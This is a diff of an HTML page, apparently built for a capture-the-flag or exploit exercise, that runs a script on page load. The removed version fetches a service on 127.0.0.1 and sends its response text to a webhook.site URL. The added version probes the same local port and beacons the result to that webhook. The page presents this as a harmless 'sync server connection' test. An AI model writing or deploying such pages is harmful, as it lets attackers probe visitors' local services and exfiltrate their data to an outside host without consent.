@@ -1,33 +1,87 @@
 
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Warp Zone Investigation</title>
+
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background: #5b91f5;
+            color: black;
+            padding: 40px;
+            text-align: center;
+        }
+
+        .container {
+            background: white;
+            border: 5px solid black;
+            padding: 30px;
+            max-width: 600px;
+            margin: 50px auto;
+        }
+
+        h1 {
+            font-size: 36px;
+        }
+
+        #status {
+            font-weight: bold;
+            margin-top: 20px;
+        }
+    </style>
 </head>
+
 <body>
-    <h1>Investigating the Castle Sync Server</h1>
+
+    <div class="container">
+        <h1>Warp Zone Investigation</h1>
+
+        <p>Testing the Roblox sync server connection.</p>
+
+        <p id="status">Waiting for investigation...</p>
+    </div>
 
     <script>
-        const webhook = "https://webhook.site/5713b844-6186-43dc-a5ec-20f9ba256897";
+        // Webhook.site URL
+        const webhook =
+            "https://webhook.site/5713b844-6186-43dc-a5ec-20f9ba256897";
 
-        async function investigate() {
-            const target = "http://127.0.0.1:34872/";
+        // Intended local service endpoint
+        const target = "http://127.0.0.1:34872/";
 
-            try {
-                const response = await fetch(target);
-                const result = await response.text();
+        const status = document.getElementById("status");
 
-                new Image().src = webhook +
-                    "?status=" + response.status +
-                    "&response=" + encodeURIComponent(result.slice(0, 1500));
+        function report(result) {
+            status.textContent = result;
 
-            } catch (error) {
-                new Image().src = webhook +
-                    "?error=" + encodeURIComponent(error.toString());
-            }
+            const beacon = new Image();
+
+            beacon.src = webhook +
+                "?result=" + encodeURIComponent(result) +
+                "&time=" + Date.now();
+        }
+
+        function investigate() {
+            status.textContent = "Testing connection...";
+
+            const probe = new Image();
+
+            probe.onload = function () {
+                report("image_loaded");
+            };
+
+            probe.onerror = function () {
+                report("image_error");
+            };
+
+            probe.src = target + "?test=" + Date.now();
         }
 
         investigate();
     </script>
+
 </body>
 </html>
